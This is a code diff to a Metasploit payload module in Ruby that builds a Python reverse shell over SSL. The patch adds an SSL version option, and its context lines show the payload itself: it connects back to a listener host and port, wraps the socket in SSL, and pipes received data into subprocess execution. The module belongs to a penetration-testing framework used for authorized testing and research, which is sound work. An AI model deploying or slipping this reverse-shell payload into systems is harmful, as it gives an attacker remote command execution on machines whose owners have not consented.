@@ -15,7 +15,7 @@ module MetasploitModule
       merge_info(
         info,
         'Name' => 'Command Shell, Reverse TCP SSL (via python)',
-        'Description' => 'Creates an interactive shell via Python, uses SSL, encodes with base64 by design. Compatible with Python 2.6-2.7 and 3.4+.',
+        'Description' => 'Creates an interactive shell via Python, uses SSL, encodes with base64 by design. Compatible with Python 2.6-2.7 and 3.4+. Explicit SSLVersion pins require Python 2.7.9+ or 3.4+.',
         'Author' => 'RageLtMan <rageltman[at]sempervictus>',
         'License' => BSD_LICENSE,
         'Platform' => 'python',
@@ -45,7 +45,7 @@ module MetasploitModule
     cmd  = "import socket as s,subprocess as r\n"
     cmd += "so=s.socket(2,1)\n"
     cmd += "so.connect(('#{datastore['LHOST']}',#{datastore['LPORT']}))\n"
-    cmd += py_ssl_wrap_socket('so')
+    cmd += py_ssl_wrap_socket('so', ssl_version: datastore['SSLVersion'])
     cmd += "while True:\n"
     cmd += "\td=so.recv(1024)\n"
     cmd += "\tif len(d)==0:\n\t\tbreak\n"
